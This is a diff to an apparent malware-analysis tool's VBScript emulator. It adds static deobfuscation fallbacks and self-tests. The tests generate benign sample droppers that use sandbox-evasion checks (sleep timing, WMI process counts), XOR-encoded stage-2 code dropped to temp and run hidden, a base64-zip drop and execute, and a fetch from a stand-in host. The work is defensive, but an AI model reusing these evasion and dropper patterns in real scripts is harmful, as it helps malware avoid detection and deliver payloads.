+def _vbs_static_children(ctx: Any, layer: Any, text: str, name: str) -> list[Child] | None:
+    """Static fallbacks when the emulator captured nothing."""
+    kids: list[Child] = []
+    for i, dec in enumerate(vbs_static_xor_decode(text)[:8]):
+        kids.append(Child(dec.encode("utf-8"), technique="XOR char-code array decode (key = array difference), static",
+                          engine=name, kind="script", lang="vbscript", name=f"xor_decoded_{i + 1}.vbs",
+                          source=layer.label(), meta={"emulator": name, "capture": "static-xor"}))
+    if not kids:
+        cleaned, fillers = vbs_strip_filler(text)
+        if fillers and cleaned != text:
+            kids.append(Child(cleaned.encode("utf-8"), technique="String-literal filler token removal "
+                              f"({len(fillers)} filler(s) stripped by a Replace() wrapper)", engine=name,
+                              kind="script", lang="vbscript", name="filler_stripped.vbs", source=layer.label(),
+                              meta={"emulator": name, "capture": "static-filler", "fillers": fillers[:5]}))
+    if kids:
+        ctx.audit_event(name, "static-fallback", detail=f"children={len(kids)}")
+    return kids or None
+
+
 def _vbs_merge(a: dict, b: dict | None) -> dict:
     if not b:
         return a
@@ -3482,6 +3974,8 @@ def _vbs_run_engine(ctx: Any, layer: Any, vba: bool, name: str) -> list[Child] |
             layer.notes.append(f"Emulator output: {s[:300]}")
     key = res.get("env_key")
     kids = emu_children(ctx, layer, res, name, eval_lang="vbscript")
+    if not kids:
+        kids = _vbs_static_children(ctx, layer, text, name)
     if key:
         layer.meta["environment_keyed"] = key
         tags = layer.meta.setdefault("tags", [])
@@ -3739,3 +4233,119 @@ def _st_vbs_env_keyed() -> None:
         assert any(b"WScript.Echo" in k.data and k.meta.get("env_key") for k in kids), kids
     finally:
         ctx.cleanup()
+
+
+def _vbs_antisandbox_sample(payload: str, take_drop_path: bool = True) -> str:
+    """Benign anti-sandbox dropper: Timer/Sleep, env length, WMI process count, XOR(A - B) decode."""
+    a = [(i * 37 + 101) % 200 + 60 for i in range(16)]
+    b = [(i * 11 + 7) % 50 for i in range(16)]
+    key = [x - y for x, y in zip(a, b)]
+    data = ";".join(str(ord(ch) ^ key[i % 16]) for i, ch in enumerate(payload))
+    cond = "ok" if take_drop_path else "Not ok"
+    return ("Dim t0, sh, cn, un, ok, w, ps, n, p, k1, k2, k, d, o, i, v, s, fso, pth, f, ex\n"
+            "t0 = Timer\nWScript.Sleep 1500\nIf 33 = 40 Then WScript.Quit\n"
+            'Set sh = CreateObject("WScript.Shell")\n'
+            'cn = sh.ExpandEnvironmentStrings("%COMPUTERNAME%")\nun = sh.ExpandEnvironmentStrings("%USERNAME%")\n'
+            "ok = True\nIf Len(cn) < 3 Or Len(un) < 1 Then ok = False\n"
+            'On Error Resume Next\nSet w = GetObject("winmgmts:")\n'
+            'Set ps = w.ExecQuery("Select * From Win32_Process")\nn = 0\n'
+            "For Each p In ps\n  n = n + 1\nNext\nIf Err.Number <> 0 Then ok = False\n"
+            "If n > 0 And n < 8 Then ok = False\nIf ps.Count < 20 Then ok = False\nOn Error GoTo 0\n"
+            "If Timer - t0 < 1.4 Then ok = False\n"
+            f"k1 = Array({', '.join(map(str, a))})\nk2 = Array({', '.join(map(str, b))})\n"
+            "ReDim k(15)\nFor i = 0 To 15\n  k(i) = k1(i) - k2(i)\nNext\n"
+            f'd = Split("{data}", ";")\nReDim o(UBound(d))\n'
+            "For i = 0 To UBound(d)\n  v = CLng(d(i)) Xor k(i Mod 16)\n  o(i) = Chr(v)\nNext\n"
+            's = Join(o, "")\n'
+            f"If {cond} Then\n"
+            '  Set fso = CreateObject("Scripting.FileSystemObject")\n'
+            '  pth = fso.GetSpecialFolder(2) & "\\stage2.vbs"\n'
+            "  Set f = fso.CreateTextFile(pth, True)\n  f.Write s\n  f.Close\n"
+            '  sh.Run """wscript.exe"" //B //NoLogo """ & pth & """", 0, True\n  fso.DeleteFile pth\n'
+            'Else\n  ex = Join(Array("E", "x", "e", "c", "u", "t", "e"), "")\n  ExecuteGlobal s\nEnd If\n')
+
+
+_VBS_TEST_STAGE2 = ('Set h = CreateObject("MSXML2.XMLHTTP")\nh.Open "GET", "http://example.test/s2.txt", False\n'
+                    'WScript.Echo "hello"')
+
+
+@selftest("vbs emulator: anti-sandbox checks pass (Timer/Sleep, env, WMI process count) + XOR(A-B) drop", "emulators")
+def _st_vbs_antisandbox() -> None:
+    res = vbs_emulate("a = Timer\nWScript.Sleep 2000\nWScript.Echo Round(Timer - a)")
+    assert res["output"] == ["2"], res
+    res = vbs_emulate('Set w = GetObject("winmgmts:\\\\.\\root\\cimv2")\n'
+                      'WScript.Echo w.ExecQuery("Select * from Win32_Process").Count >= 30, '
+                      'w.ExecQuery("Select * from Win32_Process where Name = \'explorer.exe\'").Count, '
+                      'w.ExecQuery("Select * from Win32_Process where Name = \'vmtoolsd.exe\'").Count\n'
+                      'For Each c In w.ExecQuery("Select * from Win32_ComputerSystem")\n'
+                      'WScript.Echo c.Manufacturer, c.NumberOfLogicalProcessors\nNext')
+    assert res["output"] == ["True 1 0", "Dell Inc. 8"], res
+    code = _vbs_antisandbox_sample(_VBS_TEST_STAGE2)
+    res = vbs_emulate(code)
+    assert res["error"] is None, res["error"]
+    files = {f["path"]: base64.b64decode(f["data_b64"]) for f in res["files"]}
+    assert any(p.endswith("stage2.vbs") and d.decode() == _VBS_TEST_STAGE2 for p, d in files.items()), files
+    assert any("wscript.exe" in r and "stage2.vbs" in r for r in res["runs"]), res["runs"]
+    # the other branch: ExecuteGlobal of the constructed string
+    res = vbs_emulate(_vbs_antisandbox_sample(_VBS_TEST_STAGE2, take_drop_path=False))
+    assert _VBS_TEST_STAGE2 in res["evals"] and res["output"] == ["hello"], res
+    assert "http://example.test/s2.txt" in res["urls"]
+    # static fallback solves the same decoder without the interpreter
+    assert vbs_static_xor_decode(code) == [_VBS_TEST_STAGE2]
+    ctx = AnalysisContext(code.encode(), "as.vbs")
+    try:
+        layer = ctx.add_layer(code.encode())
+        layer.kind, layer.lang = "script", "vbscript"
+        kids = _vbs_engine(ctx, layer) or []
+        assert any(k.data == _VBS_TEST_STAGE2.encode() for k in kids), kids
+        kids = _vbs_static_children(ctx, layer, code, "vbs-emulator") or []
+        assert kids and kids[0].data == _VBS_TEST_STAGE2.encode()
+    finally:
+        ctx.cleanup()
+
+
+@selftest("vbs emulator: filler-token wrapper, GetRef, XMLDOM bin.base64 -> ADODB.Stream zip -> unzip -> run",
+          "emulators")
+def _st_vbs_filler_dropper() -> None:
+    filler = "/?<=.@,~^>"
+    inner = 'WScript.Echo "hello"'
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr("hello.vbs", inner)
+    b64 = base64.b64encode(buf.getvalue()).decode()
+    parts = [b64[i:i + 24] for i in range(0, len(b64), 24)]
+
+    def lit(s: str) -> str:
+        mid = len(s) // 2
+        return f'Cl("{s[:mid]}{filler}{s[mid:]}")'
+    code = ("::::::::::::::::::::::::::::::::\n' junk comment\n" * 50
+            + "Function Cl(s)\n  Cl = Replace(s, \"" + filler + "\", \"\")\nEnd Function\n"
+            + "Function Junk(a)\n  Junk = (a * 7 + 3) Mod 11\nEnd Function\n"
+            + "Sub Go(x, z)\n"
+            + f"  Set e = x.createElement({lit('b64')})\n  e.dataType = {lit('bin.base64')}\n"
+            + "  e.Text = " + " & ".join(lit(p) if len(p) > 1 else f'"{p}"' for p in parts) + "\n"
+            + f"  Set st = CreateObject({lit('ADODB.Stream')})\n"
+            + "  st.Type = 1\n  st.Open\n  st.Write e.nodeTypedValue\n"
+            + f"  st.SaveToFile {lit('C:\\Users\\Public\\p.zip')}, 2\n  st.Close\n"
+            + f"  Set sa = CreateObject({lit('Shell.Application')})\n"
+            + '  sa.Namespace("C:\\Users\\Public").CopyHere sa.Namespace("C:\\Users\\Public\\p.zip").Items, 4\n'
+            + '  sa.ShellExecute z & "hello.vbs", "", "", "open", 1\nEnd Sub\n'
+            + f"Set dom = CreateObject({lit('Microsoft.XMLDOM')})\nq = Junk(5)\n"
+            + 'Set g = GetRef("Go")\ng dom, "C:\\Users\\Public\\"\n')
+    cleaned, fillers = vbs_strip_filler(code)
+    assert fillers == [filler] and cleaned.count(filler) == 1 and '"Microsoft.XMLDOM"' in cleaned, fillers
+    t0 = time.monotonic()
+    res = vbs_emulate(code)
+    assert res["error"] is None and time.monotonic() - t0 < 10, res["error"]
+    files = {f["path"].lower(): base64.b64decode(f["data_b64"]) for f in res["files"]}
+    assert files.get("c:\\users\\public\\p.zip", b"").startswith(b"PK"), list(files)
+    assert files.get("c:\\users\\public\\hello.vbs") == inner.encode(), list(files)
+    assert "C:\\Users\\Public\\hello.vbs" in res["runs"], res["runs"]
+    res = vbs_emulate('Function F(s)\nF = Replace(s, "' + filler + '", "")\nEnd Function\n'
+                      'Set r = GetRef("F")\nWScript.Echo r("a' + filler + 'b")')
+    assert res["output"] == ["ab"], res
+    # ':' / comment padding is cheap to tokenize
+    t0 = time.monotonic()
+    pad = (":" * 2000 + "\n" + "' " + "x" * 200 + "\n") * 500
+    res = vbs_emulate(pad + 'WScript.Echo "hello"')
+    assert res["output"] == ["hello"] and time.monotonic() - t0 < 5, res
